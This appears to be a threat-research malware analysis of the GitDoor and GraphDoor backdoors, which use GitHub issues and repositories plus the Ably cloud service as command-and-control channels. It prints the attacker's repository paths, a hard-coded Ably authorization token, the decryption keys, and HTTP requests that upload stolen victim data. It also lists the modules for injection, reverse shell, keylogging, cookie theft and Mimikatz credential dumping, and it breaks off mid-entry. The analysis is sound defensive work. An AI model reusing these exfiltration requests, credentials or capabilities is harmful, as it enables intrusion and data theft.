-Both GitDoor and GraphDoor incorporate several encryption and obfuscation techniques, including Control Flow Flattening, which obscures their genuine execution flow. They also make heavy use of indirect calls: most routines are encapsulated in several layers of helper functions that invoke one another in sequence, creating extra levels of indirection. The core payload lives deep inside these nested wrappers, which forces analysts to follow each wrapper to understand the real backdoor behavior, greatly hindering static analysis.
-
-Execution is split across multiple threaded components. Every thread is an instance of a Client class in the ably namespace. Both the class and namespace identifiers stem from mangled C++ thread function names, and the accompanying lambda names expose the precise malicious capabilities each thread implements.
-
-GitDoor (MD5 552f0a9cc5fc3755721fa49be05e8035)
-
-The backdoor first decrypts every element required to contact the GitHub C2 – its repository URL, the personal access token, the User‑Agent string, and the necessary HTTP headers. The backdoor utilizes two distinct repositories: one serves as a drop point for receiving command payloads, and the other is used to upload the results of those commands.
-
-/repos/LatonyCharnleyaW/Havo: download the command data and plug-ins
-
-/repos/LatonyCharnleyaW/Trix: upload the victim’s information and the command result
-
-The User-Agent string is:
-
-Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36
-
-The backdoor decrypts the hard‑coded configuration details, appends them to the victim’s collected system information, and then uploads the combined data to the GitHub repository as well as the Ably cloud – the detailed preparation and upload process is described below.
-
-Hardcoded Details ""type"":""serv"" ""client_version"":""1.1.6"" ""dhj_exe"":""start.exe"" ""execution_method"":""1"" ""is_need_lock"":""false"" Victim Information Public IP Internal IP Domain Username Hostname Current working directory Backdoor process name and process ID Windows version CPU type Running process name
-
-The backdoor builds a random eight‑character identifier that uniquely tags the compromised host and creates a fresh GUID to mark the active communication session. Every HTTP call includes a newly generated random string inserted into the X‑CSRF‑TOKEN header. The malware then issues a POST request to GitHub, using the GitHub API to open a new issue in the Trix repository belonging to the LatonyCharnleyaW user/organization. This request creates a new GitHub issue with the Title and Body values shown below. The malware extracts the number field from the JSON response, which represents the issue number and will be used in subsequent requests.
-
-Title: “problem [GUID]”.
-
-Body: “code [victim unique code]”
-
-POST /repos/LatonyCharnleyaW/Trix/issues Host: api.github.com Authorization: token %github_pat_token% Accept: application/json User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string% Content-Type: application/json {""body"":""code %victim_unique_code%"",""title"":""problem %generated GUID%""}
-
-The backdoor also connects to Ably at rest.ably.io using a hardcoded authorization token. This token is Base64‑encoded, and after decoding, it reveals the Ably API key, which contains the following information:
-
-App ID: identifies your specific Ably application
-
-Key ID: identifies the specific key within that app
-
-Key Secret: the private secret used for signing requests
-
-The backdoor then builds a unique filename in the format main.%victim_unique_code%.js.map, where %victim_unique_code% corresponds to the value reported when the GitHub issue is created. This file holds the harvested victim system information in both the Ably cloud and the GitHub repository. Prior to the upload, the victim system information is encrypted with AES‑256‑ECB using a randomly generated key. The ciphertext is Base64‑encoded and wrapped in a JSON object (see the example below).
-
-{""key"" : ""<%randomly generated AES key%>"", ""sec"" : ""<%AES-encrypted and base64-encoded victim system information%>""}
-
-After that, the entire JSON payload is XOR‑encrypted with the previously built unique filename, Base64‑encoded once more, and finally sent via a POST request to the Ably service and via a PUT request to the GitHub repository.
-
-Below is the POST request that sends the encrypted victim data to the Ably cloud.
-
-POST /messages Host: rest.ably.io Accept: application/json Authorization: Basic VHVGY3FnLjlId1ZxQTpIVmJEdnUwb1JidG1YQThybE1TVzM1QUJNUjZoOFMxLVMtZnpMVkFYY0dr Content-Type: application/json [{""channels"":""data:main.%victim_unique_code%.js.map"",""messages"":{""data"":{""content"":{%encrypted collected victim system info%},""name"":""part-1""}}}]
-
-After the data is sent to the Ably cloud, the malware queries /channels/comm/messages?limit=50, exposing the channel name comm. This request serves as a status check, pulling any error or success responses. If the response indicates a failure, the malware retries by posting the same payload to /channels/data/messages.
-
-To upload the collected victim system information to the GitHub repository, the backdoor first issues a GET request to /repos/LatonyCharnleyaW/Trix/contents/main.%victim_unique_code%.js.map to see whether the file main.%victim_unique_code%.js.map already exists. If the request returns “not found”, the malware follows up with a PUT request (see the example below) that creates the file in the repository to store the victim’s information.
-
-PUT /repos/LatonyCharnleyaW/Trix/contents/main.%victim_unique_code%.js.map Host: api.github.com Authorization: token %github_pat_token% Accept: application/json User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string% Content-Type: application/json {""content"":""%encrypted collected victim system info%"",""message"":""commit from INSOMNIA""}
-
-Once the victim’s system information is successfully uploaded, or if the file already exists, the malware downloads two plug-ins that perform screen‑capture (scr.ts) and process enumeration (pr.ts).
-
-To download each plug-in, the backdoor first decrypts the plug-in’s filename as well as the corresponding GitHub repository path, then issues a GET request to fetch the encrypted content of the plug-in.
-
-Below are the HTTP requests to download the scr.ts and pr.ts plug-ins.
-
-GET /repos/LatonyCharnleyaW/Havo/contents/scr.ts Host: api.github.com Authorization: token %github_pat_token% Accept: application/vnd.github.raw+json User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string% GET /repos/LatonyCharnleyaW/Havo/contents/pr.ts Host: api.github.com Authorization: token %github_pat_token% Accept: application/vnd.github.raw+json User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string%
-
-The plug-in utilizes a custom, two‑stage decryption routine to unpack its payload:
-
-Stage 1 (AES-256-ECB): the ciphertext is decrypted in 16‑byte blocks using the hard‑coded key: 12345678901234567890123456789012.
-
-Stage 2 (Proprietary Cipher XOR): the output from Stage 1 undergoes a rolling XOR operation using 16‑byte keys. The first block is decrypted using a static initialization key (\x65\x3c\x40\x16\x3d\x38\x20\xa4\x47\x14\x54\xb4\x37\x5a\x3b\x38). For all subsequent blocks, the routine uses a chaining effect where the key is derived from the ciphertext of the immediately preceding block.
-
-Once decrypted, the resulting bytes constitute the plug-in’s shellcode, which the backdoor loads directly into memory.
-
-After loading the plug-ins, the backdoor sends a POST request to apply the bug label to the newly created issue (identified by its issue number). The request is shown below.
-
-POST /repos/LatonyCharnleyaW/Trix/issues/<issue_number>/labels?rd=%random alphanumeric characters% HTTP/1.1 Host: api.github.com Connection: Keep-Alive Content-Type: application/json Accept: application/json Authorization: token %github_pat_token% User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string% Content-Length: 18 {""labels"":[""bug""]}
-
-If the issue already has the bug label, the backdoor issues a DELETE request to remove that label.
-
-DELETE /repos/LatonyCharnleyaW/Trix/issues/<issue_number>/labels/bug?rd=%random alphanumeric characters% HTTP/1.1 Host: api.github.com Connection: Keep-Alive Content-Type: application/json Accept: application/json Authorization: token %github_pat_token% User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string%
-
-The label‑or‑unlabel issue request is always followed by a GET request that pulls the contents of the Havo repository.
-
-GET /repos/LatonyCharnleyaW/Havo/contents HTTP/1.1 Host: api.github.com Connection: Keep-Alive Content-Type: application/json Accept: application/json Authorization: token %github_pat_token% User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.96 Safari/537.36 X-CSRF-TOKEN: %random string%
-
-The backdoor continuously sends both requests – labeling/unlabeling the issue as a bug and fetching the repository contents – until it receives an exit command.
-
-The content retrieval request returns a JSON array that lists filenames together with a number of other details, including the path to download the file. Every file in the list contains command data to be processed. The backdoor extracts the name property to get each filename, then searches the names for the unique victim code string. When it finds a match, it fetches that file via /repos/LatonyCharnleyaW/Havo/contents/<filename> and processes the command data as described in the Command processing section.
-
-Command processing
-
-As described earlier, the command input and its result are stored in separate GitHub repositories. In the analyzed sample, the command input is retrieved from the public Havo repository, while the command result is uploaded to the private Trix repository, which requires a GitHub personal access token for access. The command and its associated data can be retrieved from the GitHub repository by accessing the corresponding files as shown in the table below. The command‑input file follows the naming pattern main.<%victim_unique_code%>.<%random 4‑character string%>.js.<%extension%>, where <%victim_unique_code%> is the identifier reported when a GitHub issue is created, and <%extension%> specifies the command data type: kmap for keylogger data, pmap for proxy data, apmap for Ably proxy data, swp and tmp for file‑manager data, and “no extension” for shellcode data where the filename ends in .js without any extra extension.
-
-Command type
-
-Example GitHub path
-
-Load Shellcode command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.w8i6lyr9.rikh.js
-
-Keylogger command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.r256zin8.xuqa.js.kmap
-
-Proxy command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.PW7ickVf.ym30.js.pmap
-
-Ably proxy command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.w5y2t1qs.n4wq.js.apmap
-
-Filemanager command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.hmxjfyrc.q4d0.js.swp
-
-Filemanager command
-
-/repos/LatonyCharnleyaW/Havo/contents/main.hmxjfyrc.bmns.js.tmp
-
-The file content is Base64‑decoded and then XOR‑decrypted with the filename as the XOR key. This yields JSON data in the format shown below, which contains an AES key and command data that is both Base64‑encoded and AES‑encrypted.
-
-{""key"" : ""<%AES key%>"", ""sec"" : ""<%base64-encoded and AES-encrypted command data%>""}
-
-For each type of command, several commands are available. Below is a description of the supported commands for each command type:
-
-Command type
-
-Supported commands
-
-Filemanager
-
-createFolder: create a folder at a specified location
-
-loadDrives: retrieve a list of drive names
-
-scanDir: list the files and folders at a specified location
-
-deleteFile: delete a specified file
-
-uploadFile: create a file at a specified location. The data to be written to the file is received in chunks from the C2
-
-downloadFile: read a file from a specified location and send it to the C2 server in chunks
-
-Keylogger
-
-start: start capturing keystrokes
-
-stop: stop capturing keystrokes
-
-status: check whether keylogging is enabled or disabled
-
-info: send the captured keystrokes
-
-autoStartUp: check whether the file %APPDATA%\log.lock exists, and create it if it does not
-
-stopAutoStartUp: check if the file %APPDATA%\log.lock exists, and delete it if it does
-
-autoStartUp_status: check whether the file %APPDATA%\log.lock exists. If it does, send the string enable; otherwise, send the string disable When the backdoor sample starts, it checks whether the file %APPDATA%\log.lock exists. If it does, it issues a start command to initiate keylogging.
-
-Proxy
-
-start: store the received proxy plug-in configuration in a shared memory segment named Local\pc<%current_process_id%>. The configuration contains serverAddr, serverPort, remote_port, socks5_user, and socks5_password fields. Next, download the channel.ts proxy plug-in from the Havo GitHub repository (in the analyzed sample) and finally inject the downloaded plug-in code into memory
-
-stop: write the string False to the shared memory and set the proxy status to Disable
-
-status: if the proxy is running, set the status as Enable; otherwise, set the status as Disable
-
-info: send the following messages based on the string read from the shared memory
-
-If the shared memory contains the string True, send the string connected along with the proxy configuration
-
-If the shared memory contains the string False or connecting, send the string not connect
-
-For any other string, send the string Connecting
-
-Ably Proxy
-
-start: store the received proxy plug-in configuration in a shared memory segment named Local\pcs<%current_process_id%>. The configuration contains the Ably ChannelName and Token. Next, download the abchannel.ts Ably proxy plug-in from the Havo GitHub repository (in the analyzed sample) and finally inject the downloaded plug-in code into memory.
-
-stop: write the string False to the shared memory and set the Ably proxy status to Disable
-
-status: if the Ably proxy is running, set the status to Enable; otherwise, set it to Disable
-
-info: send the following messages based on the string read from the shared memory
-
-If the shared memory contains the string True, send the string connected
-
-If the shared memory contains the string False or connecting, send the string not connect
-
-For any other string, send the string Connecting
-
-Load Shellcode
-
-exit: terminate the backdoor
-
-sleep: put the backdoor into a sleep state for a specified time interval
-
-publicip: retrieve the victim’s public IP address from https://ip.sb/ and send it to the C2
-
-scload: the input consists of Base64‑encoded COFF (Common Object File Format) bytes and optional payload arguments. The COFF bytes are Base64-decoded, loaded into memory, and the entry‑point function go is invoked. Any supplied arguments are also Base64‑decoded and passed to the go function
-
-smload: the input data includes Base64‑encoded payload bytes and optional payload arguments. After decoding, the payload bytes may be an MZ executable or shellcode (consisting of a stub and executable code), which are injected into memory. The payload arguments are Base64‑decoded and written to the shared memory segment named Local\sm<%current_process_id%>
-
-Custom shellcodes
-
-Our analysis uncovered several custom shellcodes authored by the threat actor, each designed for a specific function (see the list below). Based on their operational logic, these shellcodes can be grouped into the following broad categories:
-
-Category
-
-Shellcode modules
-
-Process Injection Techniques
-
-CreateRemoteThread: implements the Windows remote‑thread creation technique for process injection
-
-SetThreadContext injection (Thread Execution Hijacking): implements the Windows thread context manipulation technique for remote code injection
-
-NtQueueApcThread: implements the APC (Asynchronous Procedure Call) injection technique using NTDLL syscalls (not via the Windows API)
-
-KernelCallbackTable: implements the process’s callback table manipulation technique to achieve code execution in a target process using NTDLL syscalls (not via the Windows API)
-
-Windows Service Activity
-
-EnumServices: enumerates all Windows services on a system and outputs detailed information about each service. It collects the following information about a service:
-
-Basic service info: name, display name, type, state
-
-Service configuration: binary path, start type, dependencies
-
-Extended properties: reset period, reboot messages, command lines
-
-Service dependencies: UUID-based dependency information
-
-CreateService: creates a new Windows service using the Windows Service Control Manager API
-
-start_service: starts a Windows service
-
-stop_service: stops a Windows service and, if necessary, its dependent services
-
-DeleteService: removes an existing Windows service using the Windows Service Control Manager API
-
-File System Activity
-
-MakeDir: creates a directory at a specified path
-
-ListDir: enumerates files and directories recursively
-
-WipeFileContent: securely erases the contents of a file by overwriting it with zeroes
-
-DeleteDirectoryRecursively: removes files, subdirectories, and the directory itself, with the option of wiping files
-
-PathFileExists: checks if a file exists
-
-Network Activity
-
-Netstat: displays active TCP connections with process information, similar to the Windows netstat command
-
-ARP: shows IP addresses mapped to MAC addresses on the local network
-
-Firewall: adds, removes, and enumerates inbound and outbound firewall rules
-
-Fileupload: uploads files to upload.gofile.io
-
-IPInfo: retrieves the network adapter name, type, description, MAC address, IP address, Hostname, DNS suffix and DNS server
-
-Process Activity
-
-Procdump: dumps the memory of the process with a specified process ID into a designated file
-
-TerminateProcess: terminates a process with a specified process ID
-
-GetProcessUserInfo: obtains the SeDebugPrivilege and retrieves the process ID, domain, and user account name for both the explorer.exe and winlogon.exe processes
-
-Command Shell Activity
-
-Execute command: uses cmd.exe to execute a specified command
-
-WinPTY shell: creates a fully interactive reverse shell using WinPTY; it supports the following:
-
-Initialization: decodes the hard‑coded Base64 strings for the binaries winpty.dll (the core WinPTY library) and winpty‑agent.exe (the helper executable for terminal management), then drops both files into the %TEMP% directory
-
-Setup: loads WinPTY, creates a terminal configuration, and sets the terminal size to 80 × 25
-
-Spawn: launches cmd.exe with correctly configured pipes
-
-Communication: starts the reader and writer threads. The writer thread listens on \\\\.\\pipe\\MyInputPipe and waits for commands from the C2 server
-
-Wait: monitors for exit conditions. When the string hklnwqxaa123 is received from the C2 server, it sends exit\r and terminates
-
-command-forwarder: opens the named pipe MyInputPipe created by the WinPTY shell. Writes the formatted command (Add carriage return and Add null terminator) to the pipe
-
-Scheduled Task Activity
-
-EnumTasks: enumerates Windows scheduled tasks (Task Scheduler jobs) and displays detailed information about each task. For each task found, it retrieves: task name, task path, enabled status, last run time, next run time, current state
-
-CreateTask: creates a new Windows scheduled task using the Task Scheduler COM API
-
-RunTask: executes a Windows scheduled task using the Task Scheduler COM API
-
-Registry Activity
-
-Registry CLI:
-
-Enumerates Windows Registry keys and values recursively
-
-Reads a registry value from a specified key using Windows API functions like RegQueryValueExW
-
-SetRegKey: sets a value in the Windows Registry
-
-User Info
-
-whoami: mimics the functionality of the whoami command:
-
-Displays the current user’s name and SID information
-
-Enumerates and displays the groups associated with the current user’s token, like the whoami /groups command-line tool
-
-Displays the privileges associated with the current user’s token in Windows, like the whoami /priv command
-
-EnumNetUser: eEnumerates users on the local or remote systems using Windows NetAPI
-
-Mode 1: lists all users
-
-Mode 2: lists only administrator users
-
-Mode 3: lists only enabled users
-
-Mode 4: lists only active users
-
-ListServerGroups: enumerates local groups on a specified server
-
-ListServerGroupMembers: enumerates members of a specified local group
-
-AddUser: creates a new Windows user account using the NetUserAdd API
-
-AddUserToGroup: adds a user to a group (either a global group or a local group)
-
-Keylogging
-
-Writes keystrokes to a file at the following path: %APPDATA%\Microsoft\SystemCertificates\Cache\logs.dat
-
-Browser Cookie Stealer
-
-Uses CookieKatz to dump cookies from Chrome, Edge, or Msedgewebview2 directly from the process memory
-
-Credential Dumping
-
-Mimikatz: the tool is named imzimzgo 2.2.0 x64. It uses the following arguments:
-
-sekurlsa::logonpasswords full is a command in the Mimikatz tool used to extract usernames, NTLM hashes, and cleartext passwords from the Windows LSASS memory space. Adding the full argument forces the tool to search deeper and display all available primary and secondary credential blocks for active user sessions.
-
-lsadump::sam is a command in the Mimikatz tool used to extract local user account NT and LM password hashes from the Windows Security Account Manager (SAM) database.
-
-Screenshot
-
-Captures screenshots of either the entire screen or a specific window identified by its PID
-
-WhatsAppKey
-
-Extracts WhatsApp’s database decryption key. The module has the following PDB path: C:\src\Dll1\WhatsAppCS\x64\Release\WhatKeyCPP.pdb
-
-PetitPotam
-
-Abuses EFSRPC to force a target to initiate NTLM authentication to an attacker-controlled destination. It accepts two parameters: <EFSRPC operation> and <executable_path>, and performs the operations described below.
-
-Creates a pipe named \\.\pipe\%08X\pipe\srvsvc, where %08X is a randomly generated eight‑digit uppercase hexadecimal value
-
-If the connection to the named pipe succeeds, launches the specified executable. If the process winlogon.exe is running, sets it as the parent process of the launched process
-
-Creates an RPC binding using the parameters below:
-
-UUID: df1941c5-fe89-4e79-bf10-463657acf44d – \PIPE\efsrpc
-
-Protocol: ncacn_np
-
-Addr [truncated for CSV - full text is in the JSON export]"
